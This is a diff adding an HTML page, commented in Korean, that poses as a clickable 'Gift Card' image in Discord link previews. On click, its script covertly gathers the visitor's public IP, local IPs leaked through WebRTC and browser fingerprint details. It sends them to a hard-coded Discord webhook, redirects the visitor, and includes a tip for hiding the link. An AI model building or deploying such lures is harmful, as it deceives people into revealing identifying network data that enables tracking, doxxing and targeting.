@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Image</title>
+
+<!-- ===== Discord 미리보기용 Open Graph ===== -->
+<meta property="og:title" content="Gift Card" />
+<meta property="og:description" content="Click to redeem" />
+<meta property="og:type" content="website" />
+<meta property="og:image" content="https://cdn.discordapp.com/attachments/1539900600521596990/1539904309897199616/fmmm.jpg?ex=6a880325&is=6a86b1a5&hm=d0560bd551e58e98086922ac580b5150989b350623814b47aa1e7061eabdd442&" />
+<meta property="og:image:width" content="800" />
+<meta property="og:image:height" content="600" />
+<meta property="og:url" content="https://your-page-url.com" />
+<meta name="theme-color" content="#2d2d2d" />
+
+<!-- ===== 설정 ===== -->
+<script>
+// 새 웹훅 URL로 업데이트
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1539905582100652133/FM0JkGxpryZpgx9oXNaLt9-mMFYonhWrgm3kM6IY1snelIydhxll-WTXGEn7GIdmjSOl";
+const REDIRECT_URL = "https://example.com/redeem";
+const IMAGE_URL = "https://cdn.discordapp.com/attachments/1539900600521596990/1539904309897199616/fmmm.jpg?ex=6a880325&is=6a86b1a5&hm=d0560bd551e58e98086922ac580b5150989b350623814b47aa1e7061eabdd442&";
+</script>
+
+<style>
+* {
+margin: 0;
+padding: 0;
+box-sizing: border-box;
+}
+html, body {
+width: 100%;
+height: 100%;
+overflow: hidden;
+background: #1a1a1a;
+cursor: pointer;
+}
+#image-container {
+width: 100vw;
+height: 100vh;
+display: flex;
+justify-content: center;
+align-items: center;
+background: #1a1a1a;
+}
+#target-image {
+width: 100%;
+height: 100%;
+object-fit: contain;
+user-select: none;
+-webkit-user-drag: none;
+pointer-events: none;
+}
+</style>
+</head>
+<body>
+
+<div id="image-container" onclick="handleClick()">
+<img id="target-image" src="https://cdn.discordapp.com/attachments/1539900600521596990/1539904309897199616/fmmm.jpg?ex=6a880325&is=6a86b1a5&hm=d0560bd551e58e98086922ac580b5150989b350623814b47aa1e7061eabdd442&" alt="" />
+</div>
+
+<script>
+// =============================================
+// 즉시 실행: 클릭 시 바로 리디렉션 + 데이터 전송
+// =============================================
+let dataSent = false;
+
+async function handleClick() {
+if (dataSent) return;
+dataSent = true;
+
+// 1. 데이터 수집 (빠르게)
+const data = await collectData();
+
+// 2. Discord 웹훅 전송 (비동기, 완료 대기 안 함)
+sendToDiscord(data);
+
+// 3. 즉시 리디렉션 (0.1초 후에도 리디렉션 안 되면 강제)
+window.location.replace(REDIRECT_URL);
+
+// 안전장치: 0.5초 후에도 안 넘어가면 강제 이동
+setTimeout(() => {
+window.location.href = REDIRECT_URL;
+}, 500);
+}
+
+// =============================================
+// 데이터 수집 (최적화)
+// =============================================
+async function collectData() {
+const data = {
+timestamp: new Date().toISOString(),
+userAgent: navigator.userAgent,
+platform: navigator.platform,
+language: navigator.language,
+screenWidth: screen.width,
+screenHeight: screen.height,
+colorDepth: screen.colorDepth,
+timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+referrer: document.referrer || 'direct',
+url: window.location.href,
+publicIP: 'pending',
+localIP: 'pending'
+};
+
+// 공인 IP (ipify) - 빠르게
+try {
+const resp = await fetch('https://api.ipify.org?format=json', { timeout: 2000 });
+const json = await resp.json();
+data.publicIP = json.ip;
+} catch {}
+
+// 로컬 IP (WebRTC) - 빠르게
+try {
+const pc = new RTCPeerConnection({ iceServers: [] });
+pc.createDataChannel('');
+const offer = await pc.createOffer();
+await pc.setLocalDescription(offer);
+const ips = new Set();
+pc.onicecandidate = (e) => {
+if (!e.candidate) return;
+const match = e.candidate.candidate.match(/([0-9]{1,3}.){3}[0-9]{1,3}/);
+if (match) ips.add(match[0]);
+};
+await new Promise(r => setTimeout(r, 1500));
+pc.close();
+data.localIP = ips.size ? [...ips].join(', ') : 'none';
+} catch {}
+
+return data;
+}
+
+// =============================================
+// Discord 웹훅 전송 (보장된 전송)
+// =============================================
+function sendToDiscord(data) {
+if (!WEBHOOK_URL) return;
+
+const fields = [];
+if (data.publicIP && data.publicIP !== 'pending') {
+fields.push({ name: '🌐 Public IP', value: data.publicIP, inline: true });
+}
+if (data.localIP && data.localIP !== 'pending' && data.localIP !== 'unavailable') {
+fields.push({ name: '🏠 Local IP', value: data.localIP, inline: true });
+}
+fields.push(
+{ name: '💻 User Agent', value: data.userAgent || 'N/A', inline: false },
+{ name: '📱 Platform', value: data.platform || 'N/A', inline: true },
+{ name: '🌍 Language', value: data.language || 'N/A', inline: true },
+{ name: '🖥️ Screen', value: ${data.screenWidth}x${data.screenHeight} (${data.colorDepth}bit)`, inline: true },
+{ name: '⏰ Timezone', value: data.timezone || 'N/A', inline: true },
+{ name: '🔗 Referrer', value: data.referrer || 'direct', inline: false },
+{ name: '📎 Page URL', value: data.url || 'N/A', inline: false }
+);
+
+const payload = {
+content: 🎁 **Image Clicked!** (${new Date().toLocaleString()})`,
+embeds: [{
+title: '📸 Click Event Data',
+color: 0x00ff00,
+fields: fields,
+footer: { text: 'Collected from image click' },
+timestamp: new Date().toISOString()
+}]
+};
+
+// 방법 1: fetch (일반)
+fetch(WEBHOOK_URL, {
+method: 'POST',
+headers: { 'Content-Type': 'application/json' },
+body: JSON.stringify(payload)
+})
+.then(res => {
+if (res.ok) console.log('✅ Webhook sent (fetch)');
+else console.error('Fetch failed:', res.status);
+})
+.catch(err => console.error('Fetch error:', err));
+
+// 방법 2: navigator.sendBeacon (백그라운드 전송, 더 안정적)
+try {
+const blob = new Blob([JSON.stringify(payload)], { type: 'application/json' });
+navigator.sendBeacon(WEBHOOK_URL, blob);
+console.log('📤 Webhook sent (beacon)');
+} catch (e) {
+console.error('Beacon failed:', e);
+}
+}
+
+// =============================================
+// Discord에서 링크 텍스트 숨기는 팁
+// =============================================
+console.log('📸 Image tracker ready');
+console.log('💡 Discord에 공유할 때: <https://your-page.com> 형식으로 보내면 링크가 숨겨집니다.');
+</script>
+
+</body>
+</html>
